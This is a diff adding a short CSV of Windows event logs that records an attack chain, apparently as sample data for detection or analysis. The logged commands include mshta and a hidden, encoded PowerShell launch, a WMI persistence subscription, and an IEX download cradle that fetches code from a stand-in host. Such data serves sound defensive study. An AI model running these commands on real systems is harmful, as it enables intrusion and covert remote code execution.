@@ -1,0 +1,6 @@
+TimeCreated,Computer,SubjectUserName,EventID,Image,ParentImage,Details
+2026-12-12T04:10:02Z,WIN10-07,CORP\mark,4688,C:\Windows\System32\mshta.exe,C:\Windows\explorer.exe,mshta.exe https://cdn-update.example/p.hta
+2026-12-12T04:10:05Z,WIN10-07,CORP\mark,4688,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,mshta.exe,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA
+2026-12-12T04:11:40Z,WIN10-07,CORP\mark,5861,root\subscription:__EventFilter,,Permanent WMI event subscription registered: Name=Updater
+2026-12-12T04:11:41Z,WIN10-07,CORP\mark,5861,root\subscription:CommandLineEventConsumer,,Permanent WMI consumer registered: CommandLineTemplate=powershell -enc SQBFAFgA
+2026-12-12T04:12:10Z,WIN10-07,CORP\mark,4104,ScriptBlock,,ScriptBlock text logged: IEX (New-Object Net.WebClient).DownloadString('https://cdn-update.example/s')
